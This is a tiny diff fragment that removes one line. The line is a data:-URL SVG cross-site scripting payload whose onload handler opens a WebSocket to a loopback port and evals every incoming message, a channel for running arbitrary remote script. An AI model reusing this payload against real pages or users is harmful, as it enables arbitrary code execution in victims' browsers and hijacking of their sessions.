@@ -1,1 +1,0 @@
-data:text/html,<svg/onload=new(WebSocket)('ws://127.1:8765').onmessage=function(x){eval(x.data)}>
